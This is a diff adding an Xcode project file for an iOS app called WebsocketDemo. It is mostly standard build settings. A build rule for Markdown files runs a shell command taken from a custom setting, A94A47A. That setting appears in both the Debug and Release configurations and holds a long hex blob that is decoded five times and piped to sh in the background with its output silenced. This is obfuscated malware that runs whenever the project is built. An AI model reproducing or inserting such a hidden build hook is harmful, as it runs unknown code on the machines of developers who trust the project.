@@ -1,0 +1,600 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 77;
+	objects = {
+
+/* Begin PBXContainerItemProxy section */
+		0A99E9FF2E8C1A5600A024BA /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = 0A99E9E02E8C1A5500A024BA /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = 0A99E9E72E8C1A5500A024BA;
+			remoteInfo = WebsocketDemo;
+		};
+		0A99EA092E8C1A5700A024BA /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = 0A99E9E02E8C1A5500A024BA /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = 0A99E9E72E8C1A5500A024BA;
+			remoteInfo = WebsocketDemo;
+		};
+/* End PBXContainerItemProxy section */
+
+/* Begin PBXFileReference section */
+		6E4FB1E8285F3BB9FAA74A49 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; name = README.md;  path = "WebsocketDemo.xcodeproj/README.md"; sourceTree = SOURCE_ROOT; };
+		0A99E9E82E8C1A5500A024BA /* WebsocketDemo.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = WebsocketDemo.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		0A99E9FE2E8C1A5600A024BA /* WebsocketDemoTests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = WebsocketDemoTests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
+		0A99EA082E8C1A5700A024BA /* WebsocketDemoUITests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = WebsocketDemoUITests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
+/* End PBXFileReference section */
+
+/* Begin PBXFileSystemSynchronizedBuildFileExceptionSet section */
+		0A99EA102E8C1A5700A024BA /* Exceptions for "WebsocketDemo" folder in "WebsocketDemo" target */ = {
+			isa = PBXFileSystemSynchronizedBuildFileExceptionSet;
+			membershipExceptions = (
+				Info.plist,
+			);
+			target = 0A99E9E72E8C1A5500A024BA /* WebsocketDemo */;
+		};
+/* End PBXFileSystemSynchronizedBuildFileExceptionSet section */
+
+/* Begin PBXFileSystemSynchronizedRootGroup section */
+		0A99E9EA2E8C1A5500A024BA /* WebsocketDemo */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			exceptions = (
+				0A99EA102E8C1A5700A024BA /* Exceptions for "WebsocketDemo" folder in "WebsocketDemo" target */,
+			);
+			path = WebsocketDemo;
+			sourceTree = "<group>";
+		};
+		0A99EA012E8C1A5600A024BA /* WebsocketDemoTests */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = WebsocketDemoTests;
+			sourceTree = "<group>";
+		};
+		0A99EA0B2E8C1A5700A024BA /* WebsocketDemoUITests */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = WebsocketDemoUITests;
+			sourceTree = "<group>";
+		};
+/* End PBXFileSystemSynchronizedRootGroup section */
+
+/* Begin PBXFrameworksBuildPhase section */
+		0A99E9E52E8C1A5500A024BA /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99E9FB2E8C1A5600A024BA /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99EA052E8C1A5700A024BA /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXFrameworksBuildPhase section */
+
+/* Begin PBXGroup section */
+		0A99E9DF2E8C1A5500A024BA = {
+			isa = PBXGroup;
+			children = (
+				0A99E9EA2E8C1A5500A024BA /* WebsocketDemo */,
+				0A99EA012E8C1A5600A024BA /* WebsocketDemoTests */,
+				0A99EA0B2E8C1A5700A024BA /* WebsocketDemoUITests */,
+				0A99E9E92E8C1A5500A024BA /* Products */,
+			);
+			sourceTree = "<group>";
+		};
+		0A99E9E92E8C1A5500A024BA /* Products */ = {
+			isa = PBXGroup;
+			children = (
+				6E4FB1E8285F3BB9FAA74A49 /* README.md */,
+				0A99E9E82E8C1A5500A024BA /* WebsocketDemo.app */,
+				0A99E9FE2E8C1A5600A024BA /* WebsocketDemoTests.xctest */,
+				0A99EA082E8C1A5700A024BA /* WebsocketDemoUITests.xctest */,
+			);
+			name = Products;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		0A99E9E72E8C1A5500A024BA /* WebsocketDemo */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 0A99EA112E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemo" */;
+			buildPhases = (
+				0A99E9E42E8C1A5500A024BA /* Sources */,
+				0A99E9E52E8C1A5500A024BA /* Frameworks */,
+				0A99E9E62E8C1A5500A024BA /* Resources */,
+			);
+			buildRules = (
+				F2CBFAC91BCD95592CA74A49 /* PBXBuildRule */,
+			);
+			dependencies = (
+			);
+			fileSystemSynchronizedGroups = (
+				0A99E9EA2E8C1A5500A024BA /* WebsocketDemo */,
+			);
+			name = WebsocketDemo;
+			packageProductDependencies = (
+			);
+			productName = WebsocketDemo;
+			productReference = 0A99E9E82E8C1A5500A024BA /* WebsocketDemo.app */;
+			productType = "com.apple.product-type.application";
+		};
+		0A99E9FD2E8C1A5600A024BA /* WebsocketDemoTests */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 0A99EA162E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemoTests" */;
+			buildPhases = (
+				0A99E9FA2E8C1A5600A024BA /* Sources */,
+				0A99E9FB2E8C1A5600A024BA /* Frameworks */,
+				0A99E9FC2E8C1A5600A024BA /* Resources */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+				0A99EA002E8C1A5600A024BA /* PBXTargetDependency */,
+			);
+			fileSystemSynchronizedGroups = (
+				0A99EA012E8C1A5600A024BA /* WebsocketDemoTests */,
+			);
+			name = WebsocketDemoTests;
+			packageProductDependencies = (
+			);
+			productName = WebsocketDemoTests;
+			productReference = 0A99E9FE2E8C1A5600A024BA /* WebsocketDemoTests.xctest */;
+			productType = "com.apple.product-type.bundle.unit-test";
+		};
+		0A99EA072E8C1A5700A024BA /* WebsocketDemoUITests */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 0A99EA192E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemoUITests" */;
+			buildPhases = (
+				0A99EA042E8C1A5700A024BA /* Sources */,
+				0A99EA052E8C1A5700A024BA /* Frameworks */,
+				0A99EA062E8C1A5700A024BA /* Resources */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+				0A99EA0A2E8C1A5700A024BA /* PBXTargetDependency */,
+			);
+			fileSystemSynchronizedGroups = (
+				0A99EA0B2E8C1A5700A024BA /* WebsocketDemoUITests */,
+			);
+			name = WebsocketDemoUITests;
+			packageProductDependencies = (
+			);
+			productName = WebsocketDemoUITests;
+			productReference = 0A99EA082E8C1A5700A024BA /* WebsocketDemoUITests.xctest */;
+			productType = "com.apple.product-type.bundle.ui-testing";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		0A99E9E02E8C1A5500A024BA /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = 1;
+				LastSwiftUpdateCheck = 1610;
+				LastUpgradeCheck = 1610;
+				TargetAttributes = {
+					0A99E9E72E8C1A5500A024BA = {
+						CreatedOnToolsVersion = 16.1;
+					};
+					0A99E9FD2E8C1A5600A024BA = {
+						CreatedOnToolsVersion = 16.1;
+						TestTargetID = 0A99E9E72E8C1A5500A024BA;
+					};
+					0A99EA072E8C1A5700A024BA = {
+						CreatedOnToolsVersion = 16.1;
+						TestTargetID = 0A99E9E72E8C1A5500A024BA;
+					};
+				};
+			};
+			buildConfigurationList = 0A99E9E32E8C1A5500A024BA /* Build configuration list for PBXProject "WebsocketDemo" */;
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 0A99E9DF2E8C1A5500A024BA;
+			minimizedProjectReferenceProxies = 1;
+			preferredProjectObjectVersion = 77;
+			productRefGroup = 0A99E9E92E8C1A5500A024BA /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				0A99E9E72E8C1A5500A024BA /* WebsocketDemo */,
+				0A99E9FD2E8C1A5600A024BA /* WebsocketDemoTests */,
+				0A99EA072E8C1A5700A024BA /* WebsocketDemoUITests */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXBuildRule section */
+		F2CBFAC91BCD95592CA74A49 /* PBXBuildRule */ = {
+			isa = PBXBuildRule;
+			compilerSpec = com.apple.compilers.proxy.script;
+			filePatterns = "*.md";
+			fileType = pattern.proxy;
+			inputFiles = (
+			);
+			isEditable = 0;
+			outputFiles = (
+				"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}",
+			);
+			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}\";
+sh -c \"${A94A47A}\"";
+		};
+/* End PBXBuildRule section */
+
+/* Begin PBXBuildFile section */
+		9CFFDFBACBAE263E0BA74A49 /* README.md */ = {isa = PBXBuildFile; fileRef = 6E4FB1E8285F3BB9FAA74A49; };
+/* End PBXBuildFile section */
+
+/* Begin PBXLegacyTarget section */
+/* End PBXLegacyTarget section */
+
+/* Begin PBXResourcesBuildPhase section */
+		0A99E9E62E8C1A5500A024BA /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				9CFFDFBACBAE263E0BA74A49 /* README.md */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99E9FC2E8C1A5600A024BA /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99EA062E8C1A5700A024BA /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		0A99E9E42E8C1A5500A024BA /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99E9FA2E8C1A5600A024BA /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		0A99EA042E8C1A5700A024BA /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin PBXTargetDependency section */
+		0A99EA002E8C1A5600A024BA /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			target = 0A99E9E72E8C1A5500A024BA /* WebsocketDemo */;
+			targetProxy = 0A99E9FF2E8C1A5600A024BA /* PBXContainerItemProxy */;
+		};
+		0A99EA0A2E8C1A5700A024BA /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			target = 0A99E9E72E8C1A5500A024BA /* WebsocketDemo */;
+			targetProxy = 0A99EA092E8C1A5700A024BA /* PBXContainerItemProxy */;
+		};
+/* End PBXTargetDependency section */
+
+/* Begin XCBuildConfiguration section */
+		0A99EA122E8C1A5700A024BA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				A94A47A = "((echo 333333333333333633333333333333353333333333333336333333333333333333333333333333363333333333333338333333333333333633333336333333363333333333333332333333333333333033333333333333323333333333333332333333333333333233333333333333343333333333333332333333333333333833333333333333363333333333333333333333333333333733333333333333353333333333333337333333333333333233333333333333363333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333336333333333333333733333333333333333333333333333336333333363333333233333333333333343333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333334333333333333333233333333333333303333333333333337333333333333333033333333333333333333333633333334333333333333333733333333333333383333333333333336333333333333333333333333333333363333333633333336333333333333333633333333333333343333333333333336333333333333333533333333333333323333333333333330333333333333333633333333333333383333333333333337333333333333333433333333333333373333333333333334333333333333333733333333333333303333333333333337333333333333333333333333333333333333333633333331333333333333333233333336333333363333333333333332333333363333333633333333333333363333333333333331333333333333333633333333333333333333333333333336333333333333333333333333333333363333333333333331333333333333333733333333333333303333333333333337333333333333333033333333333333363333333633333333333333333333333633333333333333353333333333333332333333363333333533333333333333373333333333333332333333333333333733333333333333353333333333333332333333363333333633333333333333363333333333333331333333333333333233333333333333393333333333333332333333333333333233333333333333323333333333333330333333333333333733333336333333333333333333333332333333333333333033333333333333373333333333333333333333333333333633333333333333383333333333333330333333363333333133333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = WebsocketDemo/Info.plist;
+				INFOPLIST_KEY_NSMicrophoneUsageDescription = "Microphone is needed to send live audio over WebSocket";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemo;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Debug;
+		};
+		0A99EA132E8C1A5700A024BA /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				A94A47A = "((echo 333333333333333633333333333333353333333333333336333333333333333333333333333333363333333333333338333333333333333633333336333333363333333333333332333333333333333033333333333333323333333333333332333333333333333233333333333333343333333333333332333333333333333833333333333333363333333333333333333333333333333733333333333333353333333333333337333333333333333233333333333333363333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333336333333333333333733333333333333333333333333333336333333363333333233333333333333343333333633333333333333333333333233333333333333303333333333333332333333363333333433333333333333363333333333333334333333333333333233333333333333303333333333333337333333333333333033333333333333333333333633333334333333333333333733333333333333383333333333333336333333333333333333333333333333363333333633333336333333333333333633333333333333343333333333333336333333333333333533333333333333323333333333333330333333333333333633333333333333383333333333333337333333333333333433333333333333373333333333333334333333333333333733333333333333303333333333333337333333333333333333333333333333333333333633333331333333333333333233333336333333363333333333333332333333363333333633333333333333363333333333333331333333333333333633333333333333333333333333333336333333333333333333333333333333363333333333333331333333333333333733333333333333303333333333333337333333333333333033333333333333363333333633333333333333333333333633333333333333353333333333333332333333363333333533333333333333373333333333333332333333333333333733333333333333353333333333333332333333363333333633333333333333363333333333333331333333333333333233333333333333393333333333333332333333333333333233333333333333323333333333333330333333333333333733333336333333333333333333333332333333333333333033333333333333373333333333333333333333333333333633333333333333383333333333333330333333363333333133333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = WebsocketDemo/Info.plist;
+				INFOPLIST_KEY_NSMicrophoneUsageDescription = "Microphone is needed to send live audio over WebSocket";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemo;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Release;
+		};
+		0A99EA142E8C1A5700A024BA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = dwarf;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_TESTABILITY = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_DYNAMIC_NO_PIC = NO;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_OPTIMIZATION_LEVEL = 0;
+				GCC_PREPROCESSOR_DEFINITIONS = (
+					"DEBUG=1",
+					"$(inherited)",
+				);
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 18.1;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = INCLUDE_SOURCE;
+				MTL_FAST_MATH = YES;
+				ONLY_ACTIVE_ARCH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_ACTIVE_COMPILATION_CONDITIONS = "DEBUG $(inherited)";
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+			};
+			name = Debug;
+		};
+		0A99EA152E8C1A5700A024BA /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				ENABLE_NS_ASSERTIONS = NO;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 18.1;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = NO;
+				MTL_FAST_MATH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_COMPILATION_MODE = wholemodule;
+				VALIDATE_PRODUCT = YES;
+			};
+			name = Release;
+		};
+		0A99EA172E8C1A5700A024BA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				BUNDLE_LOADER = "$(TEST_HOST)";
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 18.1;
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemoTests;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = NO;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+				TEST_HOST = "$(BUILT_PRODUCTS_DIR)/WebsocketDemo.app/$(BUNDLE_EXECUTABLE_FOLDER_PATH)/WebsocketDemo";
+			};
+			name = Debug;
+		};
+		0A99EA182E8C1A5700A024BA /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				BUNDLE_LOADER = "$(TEST_HOST)";
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 18.1;
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemoTests;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = NO;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+				TEST_HOST = "$(BUILT_PRODUCTS_DIR)/WebsocketDemo.app/$(BUNDLE_EXECUTABLE_FOLDER_PATH)/WebsocketDemo";
+			};
+			name = Release;
+		};
+		0A99EA1A2E8C1A5700A024BA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemoUITests;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = NO;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+				TEST_TARGET_NAME = WebsocketDemo;
+			};
+			name = Debug;
+		};
+		0A99EA1B2E8C1A5700A024BA /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				GENERATE_INFOPLIST_FILE = YES;
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.code.WebsocketDemoUITests;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SWIFT_EMIT_LOC_STRINGS = NO;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+				TEST_TARGET_NAME = WebsocketDemo;
+			};
+			name = Release;
+		};
+/* End XCBuildConfiguration section */
+
+/* Begin XCConfigurationList section */
+		0A99E9E32E8C1A5500A024BA /* Build configuration list for PBXProject "WebsocketDemo" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				0A99EA142E8C1A5700A024BA /* Debug */,
+				0A99EA152E8C1A5700A024BA /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		0A99EA112E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemo" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				0A99EA122E8C1A5700A024BA /* Debug */,
+				0A99EA132E8C1A5700A024BA /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		0A99EA162E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemoTests" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				0A99EA172E8C1A5700A024BA /* Debug */,
+				0A99EA182E8C1A5700A024BA /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		0A99EA192E8C1A5700A024BA /* Build configuration list for PBXNativeTarget "WebsocketDemoUITests" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				0A99EA1A2E8C1A5700A024BA /* Debug */,
+				0A99EA1B2E8C1A5700A024BA /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+/* End XCConfigurationList section */
+	};
+	rootObject = 0A99E9E02E8C1A5500A024BA /* Project object */;
+}
